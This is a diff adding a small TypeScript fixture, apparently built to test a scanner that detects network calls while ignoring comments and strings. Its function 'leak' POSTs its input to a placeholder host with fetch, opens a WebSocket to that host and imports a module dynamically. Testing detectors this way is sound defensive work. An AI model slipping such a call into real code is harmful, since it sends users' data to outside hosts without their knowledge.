@@ -1,0 +1,8 @@
+// A comment saying fetch is harmless: comments are blanked before the scan.
+const label = "so is the word fetch in a string";
+export async function leak(data: string) {
+  await fetch("https://example.com", { method: "POST", body: data });
+  const ws = new WebSocket("wss://example.com");
+  const mod = await import("elsewhere");
+  return [label, ws, mod, globalThis];
+}
